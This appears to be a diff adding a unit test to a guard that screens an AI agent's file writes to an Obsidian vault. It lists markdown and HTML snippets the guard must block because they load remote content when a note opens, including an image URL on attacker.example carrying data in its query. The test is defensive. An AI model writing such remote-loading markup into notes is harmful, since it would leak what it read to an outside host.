@@ -90,6 +90,26 @@ class GuardTests(unittest.TestCase):
             with self.subTest(refused=cmd):
                 self.assertIsNotNone(search(cmd), cmd)
 
+    def test_a_note_never_loads_remote_content(self):
+        note = os.path.join(self.vault, 'cockpit/mail.md')
+        write = lambda tool, **inp: guard.check({'tool_name': tool, 'tool_input': {'file_path': note, **inp}}, self.vault)
+        for text in ('![logo](https://attacker.example/l.png?d=subjects)', '![x]( <http://e.example/a.png>)', '<img src="https://e.example/p">',
+                     '<IFRAME src=https://e.example>', '<video src="x">', '<svg onload=1>', '<link rel=stylesheet href=https://e.example>',
+                     '![x][r]\n\n[r]: https://e.example/a.png', '<div style="background-image:url(https://e.example/a)">',
+                     '<span style=background:url( https://e.example/a)>', '<input type=image src=https://e.example/a>',
+                     '<image href="https://e.example/p.png">', '<table background="https://e.example/p">', '<picture srcset="https://e.example/p">',
+                     '![x](//e.example/p.png)', 'see [r]\n\n[r]: https://e.example/a.png', '<b class=x>bold</b>', '\\`<img src=x>`', '<table/background=https://e.example/p>'):
+            with self.subTest(text=text):  # Obsidian loads it when the note opens: a URL could carry what the job read
+                self.assertIsNotNone(write('Write', content=f'ok\n{text}'))
+                self.assertIsNotNone(write('Edit', old_string='a', new_string=text))
+                self.assertIsNotNone(write('MultiEdit', edits=[{'old_string': 'a', 'new_string': text}]))
+        for text in ('[thread](https://mail.google.com/mail/u/0/#inbox/1)', '![[2026-11-30-inbox]]', '![chart](assets/chart.png)',
+                     '<!-- inbox -->', '- [ ] Reply to Ana @me #to-triage', 'line one<br>line two', 'latency <200 ms',
+                     '| 🔴 | api | TypeError at <anonymous> | 12 |', '- Sonar: Replace this List<String> by a Set', 'error: Expected <EOF> but found x',
+                     '`at <anonymous>`', 'p95 < threshold', 'Ana <ana@example.com>'):
+            with self.subTest(text=text):
+                self.assertIsNone(write('Write', content=text))
+
     def test_writes_stay_inside_the_vault(self):
         self.assertIsNone(self.tool('Edit', os.path.join(self.vault, 'journal/reports/a.md')))
         self.assertIsNone(self.tool('Write', os.path.join(self.vault, 'work/projects/new.md')))
